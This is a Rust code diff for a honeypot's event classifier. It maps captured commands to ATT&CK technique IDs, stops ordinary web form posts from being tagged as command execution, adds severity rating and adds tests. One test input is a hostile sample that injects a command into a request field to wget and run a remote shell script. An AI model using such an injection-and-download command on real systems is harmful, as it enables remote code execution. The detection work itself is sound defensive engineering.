@@ -46,7 +46,13 @@ pub fn promote_attck_technique_fields(persona: &str, e: &mut Value) -> bool {
 
     let command = str(e, "canonical_command");
     if !command.is_empty() {
-        ids.push(attck_command_technique(&command).to_string());
+        // A web decoy keeps a request's body as canonical_command, for
+        // searching (#3559). A body is no command: only one that names a
+        // shell or a downloader is a try at running something.
+        let technique = attck_command_technique(&command);
+        if technique != "T1059" || !command_is_request_body(persona) {
+            ids.push(technique.to_string());
+        }
     }
 
     let lower_command = command.to_lowercase();
@@ -92,8 +98,18 @@ pub fn promote_attck_technique_fields(persona: &str, e: &mut Value) -> bool {
     if ids.is_empty() {
         return false;
     }
-    e["canonical_attck_techniques"] = Value::from(unique_attck_ids(ids));
+    let ids = unique_attck_ids(ids);
+    if let Some(severity) = super::severity::rate(persona, e, &ids) {
+        e["canonical_severity"] = Value::from(severity);
+    }
+    e["canonical_attck_techniques"] = Value::from(ids);
     true
+}
+
+/// Sensors whose canonical_command is the body of an HTTP request
+/// (canonical.rs), not something typed into a shell or a protocol console.
+pub(super) fn command_is_request_body(persona: &str) -> bool {
+    matches!(persona, "cisco-asa-honeypot" | "citrix-honeypot" | "tanner")
 }
 
 /// True for a login event/attempt regardless of whether credentials ended
@@ -227,6 +243,17 @@ mod tests {
         let mut e = json!({"canonical_user": "root", "canonical_pass": "toor"});
         assert!(promote_attck_technique_fields("cowrie", &mut e));
         assert_eq!(e["canonical_attck_techniques"], json!(["T1110"]));
+    }
+
+    #[test]
+    fn a_posted_form_is_no_command_execution() {
+        let mut e = json!({"event": "post", "path": "/+webvpn+/index.html", "canonical_command": "username=info&password=x"});
+        promote_attck_technique_fields("cisco-asa-honeypot", &mut e);
+        assert!(!e["canonical_attck_techniques"].to_string().contains("T1059"), "{e}");
+        let mut e = json!({"canonical_command": "x=;wget http://192.0.2.7/a.sh;/bin/sh a.sh"});
+        promote_attck_technique_fields("cisco-asa-honeypot", &mut e);
+        assert_eq!(e["canonical_attck_techniques"], json!(["T1059.004", "T1105"]));
+        assert_eq!(e["canonical_severity"], "medium", "tried in a request, not run in a shell");
     }
 
     #[test]
